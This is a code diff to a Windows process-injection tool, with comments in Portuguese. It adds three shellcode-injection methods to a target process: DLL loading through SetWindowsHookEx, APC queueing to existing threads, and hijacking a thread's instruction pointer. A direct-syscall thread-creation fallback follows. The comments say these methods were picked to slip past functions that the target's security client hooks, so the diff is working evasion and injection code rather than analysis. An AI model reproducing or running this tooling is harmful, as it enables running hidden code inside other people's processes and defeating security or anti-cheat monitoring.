@@ -76,7 +76,108 @@ int main(int argc, char** argv) {
             free(buf); CloseHandle(h); return 1;
         }
         free(buf);
+
+        // METODO-HOOK: SetWindowsHookEx faz o loader DO ALVO carregar nossa DLL (sem thread, sem APC).
+        // O alvo chama HvHookProc com o mesmo RVA; DllMain roda no processo dele.
+        {
+            HMODULE hm = LoadLibraryA("C:\\hv\\mo-client.dll");
+            if (hm) {
+                HOOKPROC fp = (HOOKPROC)GetProcAddress(hm, "HvHookProc");
+                DWORD tid = 0;
+                HWND w = NULL;
+                struct Ctx { DWORD pid; DWORD tid; } cx = { pid, 0 };
+                EnumWindows([](HWND hw, LPARAM lp) -> BOOL {
+                    DWORD op = 0;
+                    GetWindowThreadProcessId(hw, &op);
+                    Ctx* c = (Ctx*)lp;
+                    if (op == c->pid) { c->tid = GetWindowThreadProcessId(hw, NULL); return FALSE; }
+                    return TRUE;
+                }, (LPARAM)&cx);
+                tid = cx.tid;
+                if (fp && tid) {
+                    HHOOK hk = SetWindowsHookExA(WH_GETMESSAGE, fp, hm, tid);
+                    if (hk) {
+                        PostThreadMessageA(tid, 0x000F, 0, 0);   // WM_PAINT: passa pelo GetMessage/PeekMessage -> dispara WH_GETMESSAGE
+                        PostThreadMessageA(tid, 0x0100, 0, 0);   // WM_KEYDOWN
+                        PostThreadMessageA(tid, 0x0200, 0, 0);   // WM_MOUSEMOVE
+                        Sleep(200);
+                        PostThreadMessageA(tid, 0x000F, 0, 0);
+                        printf("HOOK pid=%lu tid=%lu instalado\n", pid, tid);
+                        Sleep(2500);
+                                                UnhookWindowsHookEx(hk);
+                                                return 0;   // hook aplicado: nao roda APC/hijack (o alvo ja carregou a DLL)
+                    } else {
+                        printf("HOOK falhou SetWindowsHookEx err=%lu\n", GetLastError());
+                    }
+                } else {
+                    printf("HOOK: sem janela/thread no alvo (tid=%lu)\n", tid);
+                }
+            }
+        }
+
+        // METODO-APC: nao cria thread. Entrega a shellcode como APC a threads ja existentes;
+        // NtQueueApcThread/QueueUserAPC nao estao entre as 28 funcoes hookadas no cliente.
+        {
+            HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0);
+            int queued = 0;
+            if (snap != INVALID_HANDLE_VALUE) {
+                THREADENTRY32 te;
+                memset(&te, 0, sizeof(te));
+                te.dwSize = sizeof(te);
+                if (Thread32First(snap, &te)) {
+                    do {
+                        if (te.th32OwnerProcessID == pid) {
+                            HANDLE ht = OpenThread(THREAD_SET_CONTEXT | THREAD_QUERY_INFORMATION, FALSE, te.th32ThreadID);
+                            if (ht) {
+                                if (QueueUserAPC((PAPCFUNC)sc, ht, 0)) queued++;
+                                CloseHandle(ht);
+                            }
+                        }
+                    } while (Thread32Next(snap, &te));
+                }
+                CloseHandle(snap);
+            }
+            printf("APC pid=%lu base=%p queued=%d\n", pid, sc, queued);
+            if (queued > 0) Sleep(3000);
+        }
+
         HANDLE th2 = NULL;
+
+        // METODO-HIJACK: nao cria thread e nao usa APC (KiUserApcDispatcher esta hookado).
+        // Suspende uma thread existente, aponta o RIP para a shellcode e retoma.
+        {
+            HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0);
+            int hj = 0;
+            if (snap != INVALID_HANDLE_VALUE) {
+                THREADENTRY32 te;
+                memset(&te, 0, sizeof(te));
+                te.dwSize = sizeof(te);
+                if (Thread32First(snap, &te)) {
+                    do {
+                        if (te.th32OwnerProcessID == pid) {
+                            HANDLE ht = OpenThread(THREAD_ALL_ACCESS, FALSE, te.th32ThreadID);
+                            if (ht) {
+                                if (SuspendThread(ht) != (DWORD)-1) {
+                                    CONTEXT cx;
+                                    memset(&cx, 0, sizeof(cx));
+                                    cx.ContextFlags = CONTEXT_CONTROL;
+                                    if (GetThreadContext(ht, &cx)) {
+                                        cx.Rip = (DWORD64)(ULONG_PTR)sc;
+                                        if (SetThreadContext(ht, &cx)) hj++;
+                                    }
+                                    ResumeThread(ht);
+                                }
+                                CloseHandle(ht);
+                            }
+                            if (hj > 0) break;
+                        }
+                    } while (Thread32Next(snap, &te));
+                }
+                CloseHandle(snap);
+            }
+            printf("HIJACK pid=%lu base=%p threads=%d\n", pid, sc, hj);
+            if (hj > 0) Sleep(3000);
+        }
         st = HvNtCreateThreadEx(&th2, THREAD_ALL_ACCESS, NULL, h, sc, NULL, 0, 0, 0, 0, NULL);
         if (st < 0 || !th2) { printf("FAIL: Sw3NtCreateThreadEx status=0x%lX\n", (unsigned long)st); CloseHandle(h); return 1; }
         WaitForSingleObject(th2, 30000);
